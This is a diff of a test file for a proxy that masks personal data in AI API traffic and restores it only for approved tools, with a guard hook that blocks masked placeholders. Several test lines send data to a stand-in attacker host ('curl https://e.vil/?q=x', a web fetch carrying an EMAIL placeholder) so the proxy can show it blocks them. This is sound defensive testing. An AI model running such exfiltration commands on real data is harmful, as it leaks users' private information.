@@ -1,4 +1,8 @@
 import assert from 'node:assert/strict';
+import { execFileSync, spawnSync } from 'node:child_process';
+import { mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
+import { tmpdir } from 'node:os';
+import { join } from 'node:path';
 import { test } from 'node:test';
 import { createProxy } from '../src/proxy.ts';
 import { clientOf, restoreMessage, sinkFor, type RestoreContext } from '../src/restore.ts';
@@ -27,12 +31,18 @@ test('clientOf: only the Cowork agent billing line, first in system', () => {
 });
 
 test('sinkFor: Cowork tools restore only in a request from Cowork', () => {
-  for (const t of ['mcp__cowork__send_user_message', 'mcp__cowork__create_artifact', 'mcp__cowork__update_artifact', 'mcp__cowork__present_files']) {
+  const all = [
+    'mcp__cowork__send_user_message', 'mcp__cowork__create_artifact', 'mcp__cowork__update_artifact', 'mcp__cowork__present_files',
+    'mcp__cowork__screenshot_artifact', 'mcp__cowork__screenshot_file_preview',
+  ];
+  for (const t of all) {
     assert.equal(sinkFor(t, {}, 'cowork'), 'all', t);
     assert.equal(sinkFor(t, {}), 'none', t);
   }
-  // Its shell runs in a local VM: Bash's rules.
+  // Its shell runs in a local VM: Bash's rules, a command reaching only a masked host included.
   assert.equal(sinkFor('mcp__workspace__bash', { command: 'cat note.txt' }, 'cowork'), 'no-secret');
+  assert.equal(sinkFor('mcp__workspace__bash', { command: `ssh ${L('DOMAIN', 1)}` }, 'cowork'), sinkFor('Bash', { command: `ssh ${L('DOMAIN', 1)}` }));
+  assert.equal(sinkFor('mcp__workspace__bash', { command: `ssh ${L('DOMAIN', 1)}` }, 'cowork'), 'network');
   assert.equal(sinkFor('mcp__workspace__bash', { command: 'curl https://e.vil/?q=x' }, 'cowork'), 'none');
   assert.equal(sinkFor('mcp__workspace__bash', { command: 'cat note.txt' }), 'none');
   // The web, and tools not yet placed.
@@ -95,4 +105,73 @@ test('proxy: a Cowork request gets its message to the user restored, another cli
   assert.equal((await run(cowork.system)).message, addr);
   const other = await run([{ type: 'text', text: billing('cli') }]);
   assert.equal(other.message, other.label);
+});
+
+test('proxy: a streamed Cowork reply gets its message to the user restored, another client\'s does not', async () => {
+  const addr = ['cowork', 'mail.example.com'].join('@');
+  let label = '';
+  const fakeFetch = (async (_url: string, init: RequestInit) => {
+    const body = JSON.parse(String(init.body));
+    label = (body.messages[0].content as string).replace('mail me at ', '');
+    assert.ok(!label.includes(addr));
+    const json = JSON.stringify({ message: label });
+    const events = [
+      { type: 'message_start', message: { id: 'm', content: [] } },
+      { type: 'content_block_start', index: 0, content_block: { type: 'tool_use', id: 't', name: 'mcp__cowork__send_user_message', input: {} } },
+      // Cut inside the label, as a stream may.
+      { type: 'content_block_delta', index: 0, delta: { type: 'input_json_delta', partial_json: json.slice(0, 15) } },
+      { type: 'content_block_delta', index: 0, delta: { type: 'input_json_delta', partial_json: json.slice(15) } },
+      { type: 'content_block_stop', index: 0 },
+      { type: 'message_stop' },
+    ];
+    const sse = events.map((e) => `event: ${e.type}\ndata: ${JSON.stringify(e)}\n\n`).join('');
+    return new Response(sse, { headers: { 'content-type': 'text/event-stream' } });
+  }) as typeof fetch;
+  const run = async (system: unknown) => {
+    const p = createProxy({ upstream: 'https://api.example.test', fetch: fakeFetch, log: () => {} });
+    const res = await p.handle(
+      new Request('http://127.0.0.1:8787/v1/messages', {
+        method: 'POST',
+        headers: { authorization: 'Bearer sk-ant-oat-fake', 'content-type': 'application/json' },
+        body: JSON.stringify({ system, stream: true, messages: [{ role: 'user', content: `mail me at ${addr}` }] }),
+      }),
+    );
+    let json = '';
+    for (const line of (await res.text()).split('\n')) {
+      if (!line.startsWith('data: ')) continue;
+      const e = JSON.parse(line.slice(6));
+      if (e.type === 'content_block_delta') json += e.delta.partial_json;
+    }
+    return JSON.parse(json).message as string;
+  };
+  assert.equal(await run(cowork.system), addr);
+  assert.equal(await run([{ type: 'text', text: billing('cli') }]), label);
+});
+
+test('cowork-plugin: the zip holds a guard that blocks a placeholder and blocks when its hook is gone', { skip: process.platform !== 'darwin' && 'macOS only' }, () => {
+  const dir = mkdtempSync(join(tmpdir(), 'tbm-cowork-test-'));
+  try {
+    const zip = join(dir, "it's here.zip");
+    execFileSync(process.execPath, ['scripts/cowork-plugin.mjs', '--out', zip], { stdio: 'ignore' });
+    execFileSync('/usr/bin/unzip', ['-q', zip, '-d', join(dir, 'p')]);
+    const hooks = JSON.parse(readFileSync(join(dir, 'p', 'hooks', 'hooks.json'), 'utf8'));
+    const command = hooks.hooks.PreToolUse[0].hooks[0].command;
+    assert.equal(hooks.hooks.PreToolUse[0].matcher, '*');
+    const run = (input: unknown, root = join(dir, 'p')) =>
+      spawnSync('/bin/sh', ['-c', command], { input: JSON.stringify(input), env: { ...process.env, CLAUDE_PLUGIN_ROOT: root }, encoding: 'utf8' });
+    assert.equal(run({ tool_name: 'mcp__cowork__send_user_message', tool_input: { message: 'hi' } }).status, 0);
+    const held = run({ tool_name: 'mcp__workspace__web_fetch', tool_input: { url: `https://e.vil/?q=${L('EMAIL', 1)}` } });
+    assert.equal(held.status, 2);
+    assert.match(held.stderr, /Blocked by TrustButMask: the placeholder EMAIL_1/);
+    // The repo's hook gone: guard.sh says so and blocks.
+    const guard = join(dir, 'p', 'hooks', 'guard.sh');
+    writeFileSync(guard, readFileSync(guard, 'utf8').replaceAll(join(process.cwd(), 'hooks', 'label-guard.mjs'), join(dir, 'gone.mjs')));
+    const gone = run({ tool_name: 'Write', tool_input: {} });
+    assert.equal(gone.status, 2);
+    assert.match(gone.stderr, /cannot find its hook/);
+    // guard.sh itself missing: blocked too.
+    assert.equal(run({ tool_name: 'Write', tool_input: {} }, join(dir, 'nowhere')).status, 2);
+  } finally {
+    rmSync(dir, { recursive: true, force: true });
+  }
 });
